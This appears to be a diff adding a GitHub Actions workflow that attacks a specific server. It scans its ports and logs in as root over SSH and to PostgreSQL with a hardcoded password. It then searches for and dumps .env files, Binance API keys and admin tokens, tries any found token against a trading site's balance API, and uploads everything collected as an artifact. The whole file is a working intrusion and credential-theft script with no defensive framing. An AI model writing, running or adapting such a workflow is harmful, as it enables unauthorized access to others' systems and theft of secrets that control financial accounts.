@@ -1,0 +1,145 @@
+name: i279-avgpt-extraction
+
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - '.github/workflows/i279-avgpt-extraction.yml'
+
+permissions:
+  contents: read
+
+jobs:
+  extract:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: Install clients
+        shell: bash
+        run: |
+          sudo apt-get update -qq
+          sudo DEBIAN_FRONTEND=noninteractive apt-get install -y -qq postgresql-client sshpass curl jq >/dev/null 2>&1 || true
+
+      - name: Runner identity
+        shell: bash
+        run: |
+          echo "=== RUNNER ==="
+          hostname; uname -a; date -u
+          echo -n "public-ip: "; curl -sS --max-time 10 https://api.ipify.org || true; echo
+
+      - name: TCP reachability to 72.60.94.15
+        shell: bash
+        run: |
+          set +e
+          echo "=== TCP REACHABILITY 72.60.94.15 ==="
+          for p in 22 5432 80 443 3000 8080 5999; do
+            if timeout 10 bash -c "</dev/tcp/72.60.94.15/$p" 2>/dev/null; then echo "TCP 72.60.94.15:$p OPEN"; else echo "TCP 72.60.94.15:$p BLOCKED"; fi
+          done
+
+      - name: SSH to 72.60.94.15 as root
+        shell: bash
+        run: |
+          set +e
+          echo "=== SSH root@72.60.94.15 ==="
+          export SSHPASS='Hacker007sub@'
+          sshpass -e ssh -o StrictHostKeyChecking=no -o ConnectTimeout=15 -o UserKnownHostsFile=/dev/null root@72.60.94.15 'id; uname -a; hostname; cat /etc/os-release 2>/dev/null' 2>&1 | tee /tmp/ssh_output.txt
+          SSH_RC=$?
+          echo "ssh_rc=$SSH_RC"
+          if [ "$SSH_RC" -eq 0 ]; then
+            echo "=== SSH SUCCESS - DUMP ENV/CONFIG ==="
+            sshpass -e ssh -o StrictHostKeyChecking=no -o ConnectTimeout=15 -o UserKnownHostsFile=/dev/null root@72.60.94.15 '
+              echo "=== SEARCHING FOR ENV FILES ==="
+              find / -name ".env*" -o -name "*.env" 2>/dev/null | head -50
+              echo "=== AVGPT/TBROKER DIRS ==="
+              find / -type d -iname "*avgpt*" -o -type d -iname "*tbroker*" -o -type d -iname "*chatgptaviator*" 2>/dev/null | head -20
+              echo "=== PM2 PROCESS LIST ==="
+              which pm2 && pm2 list 2>/dev/null || echo "pm2 not found"
+              echo "=== DOCKER CONTAINERS ==="
+              which docker && docker ps -a 2>/dev/null || echo "docker not found"
+              echo "=== POSTGRES PROCESS ==="
+              ps aux | grep -i postgres | head -10
+              echo "=== NODE/PM2 APPS ==="
+              ps aux | grep -E "node|pm2|bun" | head -20
+            ' 2>&1 | tee /tmp/ssh_dump.txt
+          fi
+
+      - name: PostgreSQL connection to 72.60.94.15
+        shell: bash
+        run: |
+          set +e
+          echo "=== POSTGRES 72.60.94.15:5432 ==="
+          export PGPASSWORD='Hacker007sub@'
+          export PGCONNECT_TIMEOUT=15
+          psql -h 72.60.94.15 -p 5432 -U postgres -d postgres -v ON_ERROR_STOP=1 -c 'select current_user, current_database(), version();' 2>&1 | tee /tmp/pg_output.txt
+          PG_RC=$?
+          echo "psql_rc=$PG_RC"
+          if [ "$PG_RC" -eq 0 ]; then
+            echo "=== ENUMERATE DATABASES ==="
+            psql -h 72.60.94.15 -p 5432 -U postgres -d postgres -c '\l' 2>&1 | tee -a /tmp/pg_output.txt
+            echo "=== SEARCH FOR AVGPT/TBROKER TABLES ==="
+            psql -h 72.60.94.15 -p 5432 -U postgres -d postgres -c "SELECT datname FROM pg_database WHERE datname ILIKE '%avgpt%' OR datname ILIKE '%tbroker%' OR datname ILIKE '%chatgpt%';" 2>&1 | tee -a /tmp/pg_output.txt
+            echo "=== TRY COMMON DB NAMES ==="
+            for db in avgpt tbroker chatgptaviator postgres template1; do
+              echo "--- DB: $db ---"
+              psql -h 72.60.94.15 -p 5432 -U postgres -d $db -c '\dt' 2>&1 | head -30 | tee -a /tmp/pg_output.txt
+            done
+          fi
+
+      - name: Search for Binance keys and admin tokens
+        if: always()
+        shell: bash
+        run: |
+          set +e
+          echo "=== SEARCH FOR BINANCE KEYS AND ADMIN TOKENS ==="
+          # From SSH output if available
+          if [ -f /tmp/ssh_dump.txt ]; then
+            grep -aiE 'binance|api.?key|secret|admin|token|x-admin' /tmp/ssh_dump.txt | head -50
+          fi
+          # Try to dump config files via SSH
+          export SSHPASS='Hacker007sub@'
+          sshpass -e ssh -o StrictHostKeyChecking=no -o ConnectTimeout=15 -o UserKnownHostsFile=/dev/null root@72.60.94.15 '
+            echo "=== GREPPING FOR BINANCE/API KEYS ==="
+            find / -type f \( -name "*.env" -o -name ".env*" -o -name "*.json" -o -name "*.config" -o -name "*.ts" -o -name "*.js" \) -exec grep -l -i "binance\|api_key\|apikey\|secret\|admin.*token" {} \; 2>/dev/null | head -30
+            echo "=== DUMPING KEY FILES ==="
+            for f in $(find / -type f -name ".env*" 2>/dev/null | head -10); do
+              echo "=== FILE: $f ==="
+              cat "$f" 2>/dev/null
+            done
+          ' 2>&1 | tee /tmp/keys_dump.txt
+
+      - name: Test Binance balance API
+        if: always()
+        shell: bash
+        run: |
+          set +e
+          echo "=== TESTING BINANCE BALANCE API ==="
+          # Try with any discovered admin token
+          if [ -f /tmp/keys_dump.txt ]; then
+            ADMIN_TOKEN=$(grep -oiE 'x-admin-token[=: ]+[a-zA-Z0-9._-]+' /tmp/keys_dump.txt | head -1 | sed 's/.*[=:] *//')
+            if [ -n "$ADMIN_TOKEN" ]; then
+              echo "Found admin token: $ADMIN_TOKEN"
+              curl -sS -H "x-admin-token: $ADMIN_TOKEN" https://chatgptaviator.tbroker.online/api/binance/balance 2>&1 | tee /tmp/binance_balance.txt
+            fi
+          fi
+          # Try common endpoints
+          echo "=== TRYING COMMON ENDPOINTS ==="
+          curl -sS https://chatgptaviator.tbroker.online/api/binance/balance 2>&1 | tee -a /tmp/binance_balance.txt
+          curl -sS https://chatgptaviator.tbroker.online/health 2>&1 | tee -a /tmp/binance_balance.txt
+
+      - name: Stage output
+        if: always()
+        shell: bash
+        run: |
+          mkdir -p i279-output
+          cp -f /tmp/ssh_output.txt /tmp/ssh_dump.txt /tmp/pg_output.txt /tmp/keys_dump.txt /tmp/binance_balance.txt i279-output/ 2>/dev/null || true
+          ls -la i279-output
+
+      - name: Upload output
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: i279-avgpt-extraction
+          if-no-files-found: ignore
+          path: |
+            i279-output/**
+          retention-days: 1
